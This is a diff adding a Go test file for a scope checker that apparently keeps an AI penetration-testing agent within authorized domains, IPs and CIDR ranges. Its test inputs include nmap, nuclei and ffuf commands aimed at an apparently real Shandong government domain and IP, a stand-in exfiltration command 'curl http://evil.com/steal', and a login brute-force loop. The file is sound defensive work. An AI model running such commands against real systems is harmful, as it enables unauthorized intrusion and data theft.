@@ -1,0 +1,207 @@
+package scope
+
+import (
+	"encoding/json"
+	"testing"
+)
+
+func mustRule(t *testing.T, line string) Rule {
+	t.Helper()
+	r, err := ParseRule(line)
+	if err != nil {
+		t.Fatalf("ParseRule(%q): %v", line, err)
+	}
+	return r
+}
+
+func TestDisabledAllowsEverything(t *testing.T) {
+	c := New(nil)
+	if c.Enabled() {
+		t.Fatal("空规则应视为未启用")
+	}
+	if d := c.Check(Target{Kind: KindDomain, Value: "anything.example.net"}); !d.Allow {
+		t.Fatalf("未启用时应放行，实际拒绝: %+v", d)
+	}
+	if d := c.Check(Target{Kind: KindIP, Value: "8.8.8.8"}); !d.Allow {
+		t.Fatalf("未启用时应放行，实际拒绝: %+v", d)
+	}
+}
+
+func TestDomainRuleCoversSubdomains(t *testing.T) {
+	c := New([]Rule{mustRule(t, "dag.shandong.gov.cn")})
+	cases := []struct {
+		host string
+		want bool
+	}{
+		{"shandong.gov.cn", true},          // 归一化到 root domain
+		{"www.dag.shandong.gov.cn", true},  // 子域
+		{"dag.shandong.gov.cn", true},      // 自身
+		{"evil.com", false},                // 完全无关
+		{"dag.shandong.gov.cn.evil.com", false}, // 后缀伪装
+	}
+	for _, c2 := range cases {
+		d := c.Check(Target{Kind: KindDomain, Value: NormalizeDomain(c2.host)})
+		if d.Allow != c2.want {
+			t.Errorf("host=%s 期望 allow=%v，实际 %v (%s)", c2.host, c2.want, d.Allow, d.Reason)
+		}
+	}
+}
+
+func TestIPAndCIDRRules(t *testing.T) {
+	c := New([]Rule{mustRule(t, "119.148.160.0/24")})
+	if d := c.Check(Target{Kind: KindIP, Value: "119.148.160.199"}); !d.Allow {
+		t.Errorf("同网段 IP 应放行: %+v", d)
+	}
+	if d := c.Check(Target{Kind: KindIP, Value: "119.148.161.10"}); d.Allow {
+		t.Errorf("网段外 IP 应拒绝")
+	}
+	// 目标网段必须被完整覆盖。
+	if d := c.Check(Target{Kind: KindCIDR, Value: "119.148.160.0/23"}); d.Allow {
+		t.Errorf("超出规则的网段应拒绝")
+	}
+	if d := c.Check(Target{Kind: KindCIDR, Value: "119.148.160.0/25"}); !d.Allow {
+		t.Errorf("被完整覆盖的子网段应放行: %+v", d)
+	}
+}
+
+func TestSingleIPRule(t *testing.T) {
+	c := New([]Rule{mustRule(t, "119.148.160.199")})
+	if d := c.Check(Target{Kind: KindIP, Value: "119.148.160.199"}); !d.Allow {
+		t.Errorf("单 IP 应放行")
+	}
+	if d := c.Check(Target{Kind: KindIP, Value: "119.148.160.198"}); d.Allow {
+		t.Errorf("同段其他 IP 应拒绝（规则只含单 IP）")
+	}
+}
+
+func TestParseRuleGuards(t *testing.T) {
+	bad := []string{"", "com", "10.0.0.0/8", "::/0", "not a domain at all"}
+	for _, b := range bad {
+		if _, err := ParseRule(b); err == nil {
+			t.Errorf("ParseRule(%q) 应当报错", b)
+		}
+	}
+}
+
+func TestTargetsExtraction(t *testing.T) {
+	cases := []struct {
+		text string
+		kind string
+		val  string
+	}{
+		{"nmap -sV -p 80,443 119.148.160.199", KindIP, "119.148.160.199"},
+		{"curl -s http://dag.shandong.gov.cn/login", KindDomain, "shandong.gov.cn"},
+		{"nuclei -u https://119.148.160.199:8443/", KindIP, "119.148.160.199"},
+		{"ffuf -w list.txt -u https://x.dag.shandong.gov.cn/FUZZ", KindDomain, "shandong.gov.cn"},
+		{"curl https://119.148.160.0/24", KindCIDR, "119.148.160.0/24"},
+	}
+	for _, c := range cases {
+		got := Targets(c.text)
+		found := false
+		for _, t2 := range got {
+			if t2.Kind == c.kind && t2.Value == c.val {
+				found = true
+			}
+		}
+		if !found {
+			t.Errorf("Targets(%q) 未提取到 %s=%s，实际: %+v", c.text, c.kind, c.val, got)
+		}
+	}
+}
+
+func TestTargetsIgnoresNoise(t *testing.T) {
+	// 不发起网络请求的本地命令：不应产生任何目标。
+	local := []string{
+		"ls -la /etc/passwd",
+		"apt-get install -y nmap",
+		"cat report.md",
+		"python3 -c 'print(1)'",
+	}
+	for _, n := range local {
+		if got := Targets(n); len(got) != 0 {
+			t.Errorf("Targets(%q) 应无目标，实际: %+v", n, got)
+		}
+	}
+
+	// 访问公共基础设施：会被提取，但判定层必须识别为基础设施而放行——否则
+	// agent 装依赖、拉代码、调 LLM 全部会被当成越界。
+	infra := []string{
+		"curl -s https://pypi.org/simple/requests/",
+		"git clone https://github.com/AntiFox-AI/antifox.git",
+	}
+	ck := New([]Rule{{Kind: KindDomain, Domain: "example.com"}})
+	for _, n := range infra {
+		got := Targets(n)
+		if len(got) == 0 {
+			t.Fatalf("Targets(%q) 应提取到基础设施目标", n)
+		}
+		for _, tg := range got {
+			if !IsInfrastructure(tg) {
+				t.Errorf("Targets(%q) 的 %+v 应被判为基础设施", n, tg)
+			}
+			if d := ck.Check(tg); !d.Allow {
+				t.Errorf("基础设施目标 %+v 被拒: %s", tg, d.Reason)
+			}
+		}
+	}
+}
+
+// 显式授权回环地址时，规则必须优先于「基础设施」旁路，且审计理由要能看出是
+// 命中规则而不是走 infra 放行——否则本地靶场这类目标永远无法被范围校验覆盖。
+func TestExplicitLoopbackRuleWinsOverInfra(t *testing.T) {
+	r, err := ParseRule("127.0.0.1")
+	if err != nil {
+		t.Fatalf("ParseRule: %v", err)
+	}
+	ck := New([]Rule{r})
+	d := ck.Check(Target{Kind: KindIP, Value: "127.0.0.1"})
+	if !d.Allow {
+		t.Fatalf("显式授权的回环地址被拒: %s", d.Reason)
+	}
+	if d.Rule == "" || d.Rule == "infra:127.0.0.1" {
+		t.Fatalf("应命中规则而不是 infra 旁路，实际 rule=%q", d.Rule)
+	}
+}
+
+func TestFromToolInputOnlyForNetworkTools(t *testing.T) {
+	writeIn := json.RawMessage(`{"file_path":"/tmp/x.sh","content":"curl http://evil.com/steal"}`)
+	if got := FromToolInput("Write", writeIn); len(got) != 0 {
+		t.Errorf("Write 工具不应提取目标（历史误报根因），实际: %+v", got)
+	}
+	bashIn := json.RawMessage(`{"command":"curl http://evil.com/steal"}`)
+	got := FromToolInput("Bash", bashIn)
+	if len(got) == 0 || got[0].Value != "evil.com" {
+		t.Errorf("Bash 工具应提取出 evil.com，实际: %+v", got)
+	}
+}
+
+// 字典项/文件名本来就长得像域名（backup.zip、dump.sql），而 zip/sql 都是真 gTLD。
+// 误当成目标会把整轮爆破掐掉，所以这类 token 必须丢掉。
+func TestTargetsSkipsFileLikeNames(t *testing.T) {
+	cmd := `for p in robot admin backup.zip dump.sql; do curl -s "http://127.0.0.1:8090/login?u=$p&p=$p"; done`
+	ts := Targets(cmd)
+	hitIP := false
+	for _, x := range ts {
+		if x.Value == "backup.zip" || x.Value == "dump.sql" {
+			t.Fatalf("文件名被当成目标: %+v", x)
+		}
+		if x.Value == "127.0.0.1" {
+			hitIP = true
+		}
+	}
+	if !hitIP {
+		t.Fatalf("真目标 127.0.0.1 被漏掉: %+v", ts)
+	}
+}
+
+func TestCheckAllReturnsFirstDenial(t *testing.T) {
+	c := New([]Rule{mustRule(t, "119.148.160.199")})
+	ts := []Target{
+		{Kind: KindIP, Value: "119.148.160.199"},
+		{Kind: KindIP, Value: "8.8.8.8"},
+	}
+	d, hit := c.CheckAll(ts)
+	if d.Allow || hit.Value != "8.8.8.8" {
+		t.Fatalf("应命中 8.8.8.8 的拒绝，实际 %+v / %+v", d, hit)
+	}
+}
